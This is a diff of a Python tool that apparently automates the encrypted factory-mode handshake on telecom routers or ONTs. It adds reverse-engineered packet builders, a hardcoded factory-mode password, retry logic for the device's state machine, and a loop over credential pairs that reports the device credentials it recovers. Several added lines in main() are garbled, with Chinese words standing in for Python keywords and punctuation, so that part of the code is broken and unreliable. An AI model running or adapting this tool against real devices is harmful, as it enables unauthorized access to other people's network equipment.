@@ -106,8 +106,8 @@ def build_magic(mac6, tail=None):
     if len(tl) < 6:
         tl += [0] * (6 - len(tl))
     words = [MAGIC_TABLE[b] for b in m] + tl
-    p = b''.join(struct.pack('<I', v) for v in words[:11])
-    p += struct.pack('<H', words[11])
+    # info=len(words)=12 → 报文体必须是 12 个 DWORD（48B），不能拿 2 字节收尾
+    p = b''.join(struct.pack('<I', v) for v in words[:12])
     return p, words
 def is_prime(n):
     if n < 2:
@@ -160,27 +160,40 @@ def rsa_gen(rnd=None, si_mod=30049):
     while (ev * d) % phi != 1:
         d += 1
     return dict(p=p, q=q, n=n, phi=phi, e=ev, d=d)
-def build_sendinfo(server_mac, seq, rsa, si_exp, si_mod):
-    xs = [0, rsa['d'], 0, rsa['n']]
-    arr = [pow(x, si_exp, si_mod) for x in xs]
-    data = bytes(server_mac) + b''.join(bytes(m) for m in seq)
-    arr += [pow(b, rsa['e'], rsa['n']) for b in data]
+# --- 0x40c810 组包常量：非 C 分支用固定指数/模数，并带 3421/3411 两个常量段 ---
+KEY_EXP, KEY_MOD = 0x17, 0x9E9
+MAC_CONST_A = bytes.fromhex('00ff72463421')
+MAC_CONST_B = bytes.fromhex('00ff72463411')
+def build_seq(client_mac, rnd=None):
+    """按 0x40c810：本机 MAC → 3421 → 3411 → 6 字节随机（共 24 项，N%6==0）。"""
+    rnd = rnd or random.Random()
+    return [bytes(client_mac), MAC_CONST_A, MAC_CONST_B,
+            bytes(rnd.randrange(256) for _ in range(6))]
+def build_sendinfo(server_mac, seq, rsa, si_exp, si_mod, core='C', rnd=None):
+    """C 分支: 4 个头部字 + 设备 MAC + 序列; 其余分支: 无头部字 + 固定 EXP/MOD。"""
+    rnd = rnd or random.Random()
+    if core == 'C':
+        arr = [pow(x, si_exp, si_mod) for x in (0, rsa['d'], 0, rsa['n'])]
+        exp, mod = rsa['e'], rsa['n']
+        data = bytes(server_mac) + b''.join(bytes(m) for m in seq)
+    else:
+        arr = []
+        exp, mod = KEY_EXP, KEY_MOD
+        data = b''.join(bytes(m) for m in seq)
+    arr += [pow(b, exp, mod) for b in data]
     body = b''.join(struct.pack('<I', v & 0xFFFFFFFF) for v in arr)
     return ('SendInfo.gch?info=%d|' % len(arr)).encode('latin-1') + body
-def build_seq(client_mac, pattern='aabb'):
-    return [client_mac if c == 'a' else bytes([0x00, 0xFF, 0x72, 0x46, 0x34, 0x11]) for c in pattern]
-def plain_step4(ver_s, user, pw, core, fmt=None):
-    if fmt == 'login' or (fmt is None and core == 'A'):
+def plain_step4(ms, ver_s, user, pw, core, fmt=None):
+    """原程序 0x406e60: time→version→user→pass，pass 收尾。"""
+    if fmt == 'login':
         return ('CheckLoginAuth.gch?LoginUser=%s&LoginUserPassword=%s'
                 % (user, pw)).encode('latin-1')
-    return ('CheckLoginAuth.gch?version%s&user=%s&pass=%s'
-            % (ver_s, user, pw)).encode('latin-1')
-def plain_step5(mode, fmuser, tail, core):
-    if core == 'A':
-        return ('FactoryMode.gch?FacMode=%d&FacUser=%s%s'
-                % (mode, fmuser, tail)).encode('latin-1')
-    return ('FactoryMode.gch?mode=%d&user=%s%s'
-            % (mode, fmuser, tail)).encode('latin-1')
+    return ('CheckLoginAuth.gch?time%d&version%s&user=%s&pass=%s'
+            % (ms, ver_s, user, pw)).encode('latin-1')
+def plain_step5(ms, mode, fmuser, tail, core):
+    """原程序 0x406e60: time→mode→user[→slaveip]。"""
+    return ('FactoryMode.gch?time%d&mode=%d&user=%s%s'
+            % (ms, mode, fmuser, tail)).encode('latin-1')
 def norm_version(v):
     s = str(v).strip()
     if not s.isdigit():
@@ -286,8 +299,9 @@ def run(host, port=8080, mac=None, user='telecomadmin', pw='',
         mode=2, fmuser='notused', version=None, magic_mac='client',
         rand_val=None, no_sendinfo=None, info_magic=None,
         info_simple=False, slaveip=None, close=False, timeout=5.0,
-        verbose=False, rnd=None, progress=None):
+        verbose=False, rnd=None, progress=None, _retry=0):
     rnd = rnd or random.Random()
+    ms = int(time.time() * 1000) & 0x7FFFFFFF
     res = Result()
     wf = WebFac(host, port=port, mac=mac, timeout=timeout, verbose=verbose)
     def mark(n, ok, note=''):
@@ -320,7 +334,14 @@ def run(host, port=8080, mac=None, user='telecomadmin', pw='',
     if r1 is None:
         mark(1, True, '(no response)')
     elif r1.status_code != 200:
-        mark(1, False)
+        # 400 = 状态机里还留着上一轮的 state（1：500ms，2/3/5：3s 才超时复位）
+        mark(1, False, 'step1=%d' % r1.status_code)
+        if _retry == 0:
+            wf.log('    step1=%d: state machine is dirty, wait 3.2s then restart', r1.status_code)
+            time.sleep(3.2)
+            return run(host, port, mac, user, pw, mode, fmuser, version, magic_mac,
+                       rand_val, no_sendinfo, info_magic, info_simple, slaveip, close,
+                       timeout, verbose, rnd, progress, 1)
         return res.finish()
     else:
         mark(1, True)
@@ -353,7 +374,8 @@ def run(host, port=8080, mac=None, user='telecomadmin', pw='',
         wf.log('    no branch token in response -> seed = rand60 = %d (used directly)', nr)
     else:
         tag, off = bk
-        val = txt[txt.find(tag) + off:]
+        pos = txt.find(tag)
+        val = txt[pos + off:] if pos >= 0 else ''
         nr = calc_seed(rand60, val)
         variant = '%s(%s)' % (core, tag[:-1])
         wf.log('    %s = %r → seed = ((rand60=%d × 0x1000193) %% 64 ^ %d) %% 60 = %d',
@@ -380,7 +402,7 @@ def run(host, port=8080, mac=None, user='telecomadmin', pw='',
     wf.log('    AES-192 key = %s', key.hex())
     if server_mac is None:
         server_mac = bytes(6)
-    seq = build_seq(wf.mac)
+    seq = build_seq(wf.mac, rnd)
     if rsa is None and not use_magic and not skip_si and not info_simple:
         rsa = rsa_gen(rnd, si_mod)
     plain = b''
@@ -395,10 +417,10 @@ def run(host, port=8080, mac=None, user='telecomadmin', pw='',
         plain = ('SendInfo.gch?info=%d|' % len(words)).encode('latin-1') + seg
         wf.log('    [magic] MAC=%s N=%d', ':'.join('%02X' % b for b in m[:6]), len(words))
     elif not skip_si:
-        plain = build_sendinfo(server_mac, seq, rsa, si_exp, si_mod)
+        plain = build_sendinfo(server_mac, seq, rsa, si_exp, si_mod, core, rnd)
         n3 = int(plain.split(b'info=')[1].split(b'|')[0])
-        if core == 'B' and n3 % 6:
-            wf.log('    N=%d, N%%6!=0: the B branch may reject it', n3)
+        if core != 'C' and n3 % 6:
+            wf.log('    N=%d, N%%6!=0: the device may reject it', n3)
     if skip_si:
         mark(3, True, '(SendInfo skipped)')
         code3 = None
@@ -416,9 +438,14 @@ def run(host, port=8080, mac=None, user='telecomadmin', pw='',
         wf.log('    S3 plaintext %d bytes: %r', len(plain), plain[:56])
         wf.log('    S3 response = %d, %d bytes', code3, len(r3.content))
         if code3 != 200:
+            # httpd 0x1631C：连接对端 IP 在 ADev/ARP 表里的 MAC 必须与报文内 MAC 一致
+            if code3 == 401:
+                wf.log('    S3 401 = ARP/MAC gate (httpd 0x1631C), not credentials: '
+                       'check that -m is this PC\'s real NIC MAC')
             if core == 'A' and no_sendinfo is False:
                 skip_si = True
             else:
+                mark(3, False, '(401 = MAC mismatch, check -m)' if code3 == 401 else '')
                 mark(4, False)
                 mark(5, False)
                 return res.finish()
@@ -428,7 +455,7 @@ def run(host, port=8080, mac=None, user='telecomadmin', pw='',
                      (user, pw, 'version'),
                      ('factorymode', 'nE%jA@5b', 'version')]
     for ai, (au, ap, afmt) in enumerate(attempts):
-        p4 = plain_step4(ver_s, au, ap, core, afmt)
+        p4 = plain_step4(ms, ver_s, au, ap, core, afmt)
         try:
             r4 = wf.post_enc(key, p4)
         except requests.RequestException as e:
@@ -448,6 +475,16 @@ def run(host, port=8080, mac=None, user='telecomadmin', pw='',
         if code4 == 200 and dec_ok:
             mark(4, True, ('' if ai == 0 else '(accepted on format %d)' % (ai + 1)))
             break
+        if code4 == 400 and b'State_WebFac' in (d4 or b'') and _retry == 0:
+            # 状态错了换格式没用，必须等状态机超时后从 step1 重来
+            wf.log('    step4=400 State_WebFac is wrong -> wait 3.2s and restart the five steps')
+            time.sleep(3.2)
+            return run(host, port, mac, user, pw, mode, fmuser, version, magic_mac,
+                       rand_val, no_sendinfo, info_magic, info_simple, slaveip, close,
+                       timeout, verbose, rnd, progress, 1)
+        if code4 == 401:
+            wf.log('    S4 401 = credentials rejected (httpd 0x2479C): user must be the '
+                   'device web admin, pass must sit at the end of the string')
         if code4 != 401 and code4 != 400:
             mark(4, False)
             break
@@ -458,7 +495,7 @@ def run(host, port=8080, mac=None, user='telecomadmin', pw='',
     if close:
         p5 = ('FactoryMode.gch?close%s' % tail5).encode('latin-1')
     else:
-        p5 = plain_step5(mode, fmuser, tail5, core)
+        p5 = plain_step5(ms, mode, fmuser, tail5, core)
     try:
         r5 = wf.post_enc(key, p5)
     except requests.RequestException as e:
@@ -525,8 +562,8 @@ def main():
     combos = list(zip(users, pws))
     if len(combos) > 4:
         combos = combos[:4]
-        if a.verbose:
-            print('note: more than %d pairs, only the first %d will run' % (4, 4))
+        print('note: %d pairs given, only the first %d will run (5 steps × 4 pairs is '
+              'the device friendliest ceiling)' % (len(list(zip(users, pws))), 4))
     total = len(combos)
     if a.verbose:
         print('target = %s:%d   %d credential pair(s)' % (a.ip, a.port, total))
@@ -539,25 +576,25 @@ def main():
             marks.append((n, ok))
             if a.verbose:
                 print('  facStep %d: %s%s' % (n, 'OK!' if ok else 'FAIL!',
-                                              ('  ' + note) if note else ''))
+                                              ('  ' + note) if 笔记 else ''))
         if a.verbose:
             print('[%d/%d] user=%s pass=%s' % (idx, total, u, p))
         res = run(a.ip, port=a.port, mac=a.mac, user=u, pw=p,
-                  mode=2, fmuser='notused', version=None,
-                  magic_mac='client', rand_val=None,
-                  no_sendinfo=None, info_magic=None, info_simple=False,
+                  mode=2, fmuser='notused', version=无,
+                  magic_mac='client', rand_val=无,
+                  no_sendinfo=无, info_magic=无, info_simple=False,
                   slaveip=a.slaveip, close=a.close,
                   timeout=5.0, verbose=a.verbose,
                   rnd=random.Random(seed_base.random()), progress=progress)
-        tag = ' '.join('%d:%s' % (n, 'OK' if ok else 'X') for n, ok in marks)
-        done = (not res.failed) if a.close else res.ok
+        tag = ' '。join('%d:%s' % (n, 'OK' if ok else 'X') for n, ok in marks)
+        done = (不 res.failed) if a.close else res.ok
         if res.error:
             print('[%d/%d] user=%s pass=%s -> aborted (%s)' % (idx, total, u, p, res.error))
         elif done:
             print('[%d/%d] user=%s pass=%s -> OK  %s  core=%s seed=%d'
                   % (idx, total, u, p, tag, res.core, res.seed))
             hits.append((u, p, res))
-            if not a.all:
+            if 不 a.所有:
                 break
         else:
             print('[%d/%d] user=%s pass=%s -> FAIL %s  core=%s step4=%s'
@@ -577,9 +614,10 @@ def main():
             print('Hit: user=%s pass=%s -> user=%s  pass=%s' % (u, p, r.cred[0], r.cred[1]))
         return 0
     print('all %d credential pair(s) failed to yield credentials' % total)
-    if not a.verbose:
+    if 不 a.verbose:
         print('  tip: add -v for per-step detail; step4=401 usually means wrong '
               'credentials, 400 usually means a stale state')
     return 1
 if __name__ == '__main__':
     sys.exit(main())
+
